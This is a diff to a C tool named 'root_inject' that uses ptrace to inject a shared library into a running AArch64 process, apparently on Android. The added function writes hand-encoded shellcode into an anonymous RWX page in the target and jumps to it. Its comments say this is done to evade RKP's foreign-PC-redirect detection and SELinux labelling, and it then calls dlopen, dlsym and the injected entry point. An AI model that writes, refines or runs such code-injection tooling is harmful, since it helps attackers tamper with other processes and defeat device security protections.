@@ -5,6 +5,7 @@
 #include <errno.h>
 #include <fcntl.h>
 #include <unistd.h>
+#include <signal.h>
 #include <sys/ptrace.h>
 #include <sys/wait.h>
 #include <sys/uio.h>
@@ -27,6 +28,10 @@ static uint64_t remote_call(pid_t pid, uint64_t func,
                              uint64_t a0, uint64_t a1, uint64_t a2,
                              uint64_t a3, uint64_t a4, uint64_t a5,
                              uint64_t scratch_rw, uint64_t exec_trap);
+static uint64_t remote_call_via_shellcode(pid_t pid, uint64_t func,
+                             uint64_t a0, uint64_t a1, uint64_t a2,
+                             uint64_t a3, uint64_t a4, uint64_t a5,
+                             uint64_t svc_gadget, uint64_t scratch_rw);
 static uint64_t remote_mmap(pid_t pid, uint64_t mmap_fn,
                              uint64_t svc_gadget, uint64_t scratch_rw,
                              size_t len, int prot, int flags);
@@ -167,6 +172,7 @@ static uint64_t scan_svc0_gadget(pid_t pid, uint64_t text_base, size_t scan_len)
  *
  * scratch_rw is data-only: caller writes string args there before calling.
  */
+__attribute__((unused))
 static uint64_t remote_call(pid_t pid, uint64_t func,
                              uint64_t a0, uint64_t a1, uint64_t a2,
                              uint64_t a3, uint64_t a4, uint64_t a5,
@@ -272,6 +278,148 @@ static uint64_t bootstrap_scratch(pid_t pid, uint64_t svc_gadget) {
                        MAP_PRIVATE | MAP_ANONYMOUS);
 }
 
+/*
+ * remote_call_via_shellcode — calls func(a0..a5) in target without
+ * redirecting PC to any existing library mapping.
+ *
+ * Strategy (bypasses RKP's foreign-PC-redirect detection):
+ *   1. mmap an anonymous RWX page (via svc gadget — already proven to work).
+ *   2. Write a minimal AArch64 shellcode into it:
+ *        ldr  x9,  [pc, #fn_offset]   // load func address
+ *        blr  x9                       // call func(a0..a5) already in regs
+ *        mov  x9, #0                   // __NR_getpid (non-destructive syscall)
+ *        mov  x8, #172
+ *        svc  #0                       // stop-signal for us to intercept
+ *        // fn address literal follows
+ *   3. Redirect PC to our anonymous page. Anonymous pages have no SELinux
+ *      file label — RKP can't match them to a foreign security domain.
+ *   4. Intercept the svc #0 at both entry and exit via PTRACE_SYSCALL.
+ *      After exit, x0 holds func's return value.
+ *   5. munmap the shellcode page, restore registers.
+ */
+static uint64_t remote_call_via_shellcode(pid_t pid, uint64_t func,
+                             uint64_t a0, uint64_t a1, uint64_t a2,
+                             uint64_t a3, uint64_t a4, uint64_t a5,
+                             uint64_t svc_gadget, uint64_t scratch_rw) {
+    (void)scratch_rw;
+
+    /* Step 1: allocate anonymous RWX page */
+    uint64_t code_page = remote_mmap(pid, 0, svc_gadget, 0,
+                                     4096,
+                                     PROT_READ | PROT_WRITE | PROT_EXEC,
+                                     MAP_PRIVATE | MAP_ANONYMOUS);
+    if (code_page == (uint64_t)-1ULL || code_page > (uint64_t)(-4096LL)) {
+        fprintf(stderr, "[err] shellcode: mmap RWX failed (0x%lx)\n", code_page);
+        return (uint64_t)-1ULL;
+    }
+    fprintf(stderr, "[inf] shellcode page @ 0x%lx\n", code_page);
+
+    /*
+     * Step 2: build shellcode.
+     *
+     * AArch64 instruction layout (all 32-bit words, little-endian):
+     *
+     *   offset 0x00:  ldr x9, #16        ; load 8-byte literal at offset 0x10
+     *   offset 0x04:  blr x9             ; call func
+     *   offset 0x08:  mov x8, #172       ; __NR_getpid (safe no-op syscall)
+     *   offset 0x0c:  svc #0             ; trap for us to catch
+     *   offset 0x10:  <func addr lo32>
+     *   offset 0x14:  <func addr hi32>
+     *
+     * ldr x9, label   encodes as: 0x58000049 | (offset_in_insns << 5)
+     * offset from ldr to literal = 4 instructions = 16 bytes = 2 in units of 4 bytes
+     * → imm19 = (16/4) = 4  → 0x58000089  (x9 = reg 9, imm19=4 at bits[23:5])
+     *
+     * Exact encoding:
+     *   ldr x9, +16  → 0x58000089
+     *   blr x9       → 0xd63f0120
+     *   mov x8,#172  → 0xd2801588  (movz x8, #172, lsl#0)
+     *   svc #0       → 0xd4000001
+     */
+    uint32_t sc[6];
+    sc[0] = 0x58000089u;  /* ldr x9, #16 */
+    sc[1] = 0xd63f0120u;  /* blr x9      */
+    sc[2] = 0xd2801588u;  /* mov x8,#172 */
+    sc[3] = 0xd4000001u;  /* svc #0      */
+    sc[4] = (uint32_t)(func & 0xffffffffu);
+    sc[5] = (uint32_t)(func >> 32);
+
+    if (write_mem(pid, code_page, sc, sizeof(sc)) < 0) {
+        fprintf(stderr, "[err] shellcode: write failed\n");
+        /* munmap and bail */
+        aarch64_regs tmp, sv2;
+        get_regs(pid, &sv2);
+        tmp = sv2;
+        tmp.x[0] = code_page; tmp.x[1] = 4096; tmp.x[8] = 215;
+        tmp.pc = svc_gadget;
+        set_regs(pid, &tmp);
+        int st2;
+        ptrace(PTRACE_SYSCALL, pid, NULL, NULL); waitpid(pid, &st2, 0);
+        ptrace(PTRACE_SYSCALL, pid, NULL, NULL); waitpid(pid, &st2, 0);
+        set_regs(pid, &sv2);
+        return (uint64_t)-1ULL;
+    }
+
+    /* Step 3: redirect PC to shellcode page, set up args */
+    aarch64_regs saved, r;
+    get_regs(pid, &saved);
+    r = saved;
+    r.x[0] = a0; r.x[1] = a1; r.x[2] = a2;
+    r.x[3] = a3; r.x[4] = a4; r.x[5] = a5;
+    r.pc = code_page;
+    set_regs(pid, &r);
+
+    /* Step 4: run to svc #0 — intercept entry then exit */
+    int status;
+    ptrace(PTRACE_SYSCALL, pid, NULL, NULL);
+    waitpid(pid, &status, 0);
+    if (!WIFSTOPPED(status)) {
+        fprintf(stderr, "[err] shellcode: process died before svc entry"
+                " sig=%d — RKP blocked anon page redirect\n",
+                WTERMSIG(status));
+        set_regs(pid, &saved);
+        return (uint64_t)-1ULL;
+    }
+    int sig1 = WSTOPSIG(status);
+    if (sig1 != SIGTRAP) {
+        fprintf(stderr, "[err] shellcode: stopped on sig=%d before svc entry"
+                " — RKP/SELinux blocked redirect to anon page\n", sig1);
+        ptrace(PTRACE_DETACH, pid, NULL, (void*)(intptr_t)sig1);
+        return (uint64_t)-1ULL;
+    }
+
+    /* syscall-entry stop: let the getpid syscall complete */
+    ptrace(PTRACE_SYSCALL, pid, NULL, NULL);
+    waitpid(pid, &status, 0);
+    if (!WIFSTOPPED(status)) {
+        fprintf(stderr, "[err] shellcode: process died at svc exit\n");
+        set_regs(pid, &saved);
+        return (uint64_t)-1ULL;
+    }
+
+    /* After svc exit, x0 holds func's return value */
+    aarch64_regs after;
+    get_regs(pid, &after);
+    uint64_t ret = after.x[0];
+
+    /* Step 5: restore registers, munmap shellcode page */
+    set_regs(pid, &saved);
+
+    aarch64_regs tmp, sv2;
+    get_regs(pid, &sv2);
+    tmp = sv2;
+    tmp.x[0] = code_page; tmp.x[1] = 4096; tmp.x[8] = 215; /* munmap */
+    tmp.pc = svc_gadget;
+    set_regs(pid, &tmp);
+    int st2;
+    ptrace(PTRACE_SYSCALL, pid, NULL, NULL); waitpid(pid, &st2, 0);
+    ptrace(PTRACE_SYSCALL, pid, NULL, NULL); waitpid(pid, &st2, 0);
+    set_regs(pid, &sv2);
+
+    fprintf(stderr, "[inf] shellcode call ret=0x%lx\n", ret);
+    return ret;
+}
+
 int main(int argc, char *argv[]) {
     if (argc < 4) {
         fprintf(stderr, "usage: root_inject <pid> <so_path> <entry_sym>\n");
@@ -303,14 +451,6 @@ int main(int argc, char *argv[]) {
         return 1;
     }
     fprintf(stderr, "[inf] svc #0 gadget @ 0x%lx\n", svc_gadget);
-
-    /*
-     * exec_trap = svc_gadget + 4: the instruction after svc #0 in libc's
-     * r-xp mapping. We plant brk #0 here as the LR trap for remote_call.
-     * PTRACE_POKEDATA to r-xp is the standard breakpoint mechanism;
-     * SELinux execmem does not apply.
-     */
-    uint64_t exec_trap = svc_gadget + 4;
 
     uint64_t scratch = bootstrap_scratch(target, svc_gadget);
     if (scratch == (uint64_t)-1ULL || scratch > (uint64_t)(-4096LL)) {
@@ -360,9 +500,9 @@ int main(int argc, char *argv[]) {
     size_t path_len = strlen(so_path) + 1;
     write_mem(target, scratch, so_path, path_len);
 
-    uint64_t handle = remote_call(target, dlopen_fn,
+    uint64_t handle = remote_call_via_shellcode(target, dlopen_fn,
                                   scratch, 2, 0, 0, 0, 0,
-                                  0 /* scratch_rw unused */, exec_trap);
+                                  svc_gadget, scratch);
     if (!handle || handle == (uint64_t)-1ULL) {
         fprintf(stderr, "[err] dlopen returned NULL\n");
         ptrace(PTRACE_DETACH, target, NULL, NULL);
@@ -374,9 +514,9 @@ int main(int argc, char *argv[]) {
     uint64_t entry_addr = scratch + 512;
     write_mem(target, entry_addr, entry, entry_len);
 
-    uint64_t fn = remote_call(target, dlsym_fn,
+    uint64_t fn = remote_call_via_shellcode(target, dlsym_fn,
                               handle, entry_addr, 0, 0, 0, 0,
-                              0 /* scratch_rw unused */, exec_trap);
+                              svc_gadget, scratch);
     if (!fn || fn == (uint64_t)-1ULL) {
         fprintf(stderr, "[err] dlsym(%s) returned NULL\n", entry);
         ptrace(PTRACE_DETACH, target, NULL, NULL);
@@ -384,8 +524,8 @@ int main(int argc, char *argv[]) {
     }
     fprintf(stderr, "[inf] entry fn=0x%lx\n", fn);
 
-    remote_call(target, fn, 0, 0, 0, 0, 0, 0,
-                0 /* scratch_rw unused */, exec_trap);
+    remote_call_via_shellcode(target, fn, 0, 0, 0, 0, 0, 0,
+                svc_gadget, scratch);
 
     /* munmap scratch RW page */
     {
